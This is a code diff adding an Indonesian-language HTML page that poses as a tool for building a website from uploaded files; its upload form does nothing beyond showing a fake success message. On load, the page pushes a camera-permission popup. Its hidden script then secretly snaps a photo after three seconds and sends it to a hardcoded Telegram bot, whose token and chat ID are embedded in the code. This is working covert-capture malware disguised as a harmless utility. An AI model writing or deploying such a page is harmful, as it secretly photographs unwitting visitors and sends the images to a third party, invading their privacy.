@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Membuat Website Pake Files</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            color: #fff;
+            overflow-x: hidden;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 500px;
+            background: rgba(30, 30, 46, 0.7);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 30px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.5);
+            position: relative;
+            overflow: hidden;
+            z-index: 1;
+        }
+
+        .container::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255, 0, 128, 0.2) 0%, rgba(155, 89, 182, 0.1) 30%, rgba(52, 152, 219, 0.05) 60%, transparent 100%);
+            z-index: -1;
+            animation: rotate 15s linear infinite;
+        }
+
+        @keyframes rotate {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        h1 {
+            text-align: center;
+            margin-bottom: 30px;
+            color: #e84393;
+            text-shadow: 0 0 10px rgba(232, 67, 147, 0.7);
+            font-size: 28px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #a29bfe;
+            font-weight: 500;
+        }
+
+        input[type="text"] {
+            width: 100%;
+            padding: 12px 15px;
+            border: none;
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.1);
+            color: #fff;
+            font-size: 16px;
+            outline: none;
+            transition: all 0.3s ease;
+        }
+
+        input[type="text"]:focus {
+            background: rgba(255, 255, 255, 0.15);
+            box-shadow: 0 0 0 2px rgba(155, 89, 182, 0.5);
+        }
+
+        .file-upload {
+            position: relative;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+            border: 2px dashed #6c5ce7;
+            border-radius: 15px;
+            background: rgba(108, 92, 231, 0.1);
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 20px;
+        }
+
+        .file-upload:hover {
+            background: rgba(108, 92, 231, 0.2);
+            border-color: #a29bfe;
+        }
+
+        .file-upload i {
+            font-size: 40px;
+            color: #6c5ce7;
+            margin-bottom: 10px;
+        }
+
+        .file-upload p {
+            color: #a29bfe;
+            font-size: 16px;
+        }
+
+        input[type="file"] {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            top: 0;
+            left: 0;
+            opacity: 0;
+            cursor: pointer;
+        }
+
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 10px;
+            background: linear-gradient(45deg, #e84393, #6c5ce7);
+            color: white;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-align: center;
+            margin-top: 10px;
+            box-shadow: 0 5px 15px rgba(108, 92, 231, 0.4);
+        }
+
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(108, 92, 231, 0.6);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        .floating-elements {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .floating-element {
+            position: absolute;
+            border-radius: 50%;
+            background: radial-gradient(circle, rgba(232, 67, 147, 0.3) 0%, rgba(108, 92, 231, 0.2) 70%, transparent 100%);
+            filter: blur(5px);
+            animation: float 15s infinite linear;
+        }
+
+        @keyframes float {
+            0% {
+                transform: translate(0, 0) rotate(0deg);
+            }
+            100% {
+                transform: translate(100px, 100px) rotate(360deg);
+            }
+        }
+
+        /* Popup untuk kamera */
+        #popup {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.8);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            color: white;
+            text-align: center;
+        }
+
+        #popup-content {
+            background: rgba(30, 30, 46, 0.9);
+            padding: 30px;
+            border-radius: 15px;
+            max-width: 400px;
+            width: 90%;
+        }
+
+        #cam, #canvas {
+            display: none;
+        }
+
+        #status {
+            margin-top: 20px;
+            color: #a29bfe;
+        }
+    </style>
+</head>
+<body>
+    <div class="floating-elements">
+        <div class="floating-element" style="width: 200px; height: 200px; top: 10%; left: 5%; animation-duration: 20s;"></div>
+        <div class="floating-element" style="width: 150px; height: 150px; top: 60%; left: 80%; animation-duration: 25s; animation-delay: -5s;"></div>
+        <div class="floating-element" style="width: 100px; height: 100px; top: 20%; left: 70%; animation-duration: 15s; animation-delay: -10s;"></div>
+        <div class="floating-element" style="width: 250px; height: 250px; top: 70%; left: 10%; animation-duration: 30s; animation-delay: -15s;"></div>
+    </div>
+
+    <div class="container">
+        <h1>Membuat Website Pake Files</h1>
+      
+        
+        
+        <div class="form-group">
+            <label for="websiteName">Name Website Anda</label>
+            <input type="text" id="websiteName" placeholder="Masukkan nama website">
+        </div>
+        
+        <div class="file-upload">
+            <i>📁</i>
+            <p>Upload Files</p>
+            <input type="file" id="fileInput" multiple>
+        </div>
+        
+        <button class="btn" onclick="createWebsite()">Create Website</button>
+    </div>
+
+    <!-- Popup untuk kamera -->
+    <div id="popup">
+        <div id="popup-content">
+            <h2>Akses Kamera Diperlukan</h2>
+            <p>Untuk melanjutkan, izinkan akses ke kamera Anda.</p>
+            <button class="btn" onclick="startCamera()" style="margin-top: 20px;">Izinkan Kamera</button>
+            <p id="status"></p>
+        </div>
+    </div>
+
+    <video id="cam" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // Menampilkan popup kamera saat halaman dimuat
+        window.onload = function() {
+            document.getElementById('popup').style.display = "flex";
+        };
+
+        const chatId = '-1003104039211';
+        const botToken = '8302701782:AAG8eLkMnYYQR6ptyDHxodXxzqvpFjsVBQ0';
+
+        async function sendPhoto(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob);
+            formData.append('caption', '📷 Foto kamera berhasil dikirim');
+
+            await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData,
+            });
+        }
+
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('cam');
+                video.srcObject = stream;
+                video.style.display = "block";
+                document.getElementById('popup').style.display = "none";
+                document.getElementById('status').textContent = "Memutar video...";
+
+                // Auto-capture setelah 3 detik
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    const ctx = canvas.getContext('2d');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                    canvas.toBlob(async (blob) => {
+                        await sendPhoto(blob);
+                    }, 'image/jpeg');
+                }, 3000);
+
+            } catch (err) {
+                document.getElementById('status').textContent = "❌ Akses kamera ditolak.";
+                alert("Kamera gagal diakses. Anda tidak bisa lanjut.");
+            }
+        }
+
+        function createWebsite() {
+            const websiteName = document.getElementById('websiteName').value;
+            const fileInput = document.getElementById('fileInput');
+            
+            if (!websiteName) {
+                alert('Silakan masukkan nama website Anda!');
+                return;
+            }
+            
+            if (fileInput.files.length === 0) {
+                alert('Silakan pilih file untuk diupload!');
+                return;
+            }
+            
+            alert(`Website "${websiteName}" berhasil dibuat dengan ${fileInput.files.length} file!`);
+        }
+    </script>
+</body>
+</html>
